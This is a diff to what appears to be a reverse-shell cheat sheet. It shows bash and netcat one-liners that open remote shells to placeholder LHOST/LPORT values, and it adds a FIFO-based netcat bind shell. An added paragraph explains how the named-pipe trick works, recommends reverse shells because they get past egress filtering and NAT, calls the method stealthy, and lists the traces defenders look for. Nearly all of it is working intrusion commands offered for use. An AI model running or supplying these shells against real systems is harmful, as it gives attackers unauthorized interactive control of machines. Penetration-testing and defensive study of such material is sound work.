@@ -86,8 +86,11 @@ bash -c 'bash -i >& /dev/tcp/<LHOST>/<LPORT> 0>&1'    # bash reverse shell throu
 
 ```bash
 nc -e /bin/sh <LHOST> <LPORT>                                                                   # netcat reverse shell with -e
-mkfifo /tmp/shell; nc <LHOST> <LPORT> 0</tmp/shell | /bin/sh >/tmp/shell 2>&1; rm /tmp/shell    # netcat reverse shell without -e
+mkfifo /tmp/shell; nc <LHOST> <LPORT> 0</tmp/shell | /bin/sh >/tmp/shell 2>&1; rm /tmp/shell    # netcat reverse shell without -e (FIFO)
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -lvnp <LPORT> > /tmp/f           # netcat bind shell without -e (FIFO)
 ```
+
+> The FIFO variants cover `nc` builds without `-e`. The named pipe loops the shell's output back to its input: `cat /tmp/f` feeds the shell, `> /tmp/f` returns the other side's keystrokes. **Reverse** (line 2) dials out to your listener — prefer it, since egress is usually allowed and it crosses NAT. **Bind** (line 3) listens on the target; you connect in with `nc <RHOST> <LPORT>`, so it needs an inbound-reachable port and is unauthenticated (anyone reaching the port gets the shell). Clean up `/tmp/f` afterward. Native tools, no binary on disk — stealthy, but `/tmp` FIFO creation and a process listening on an odd port are the tells a defender watches for.
 
 ## Python
 
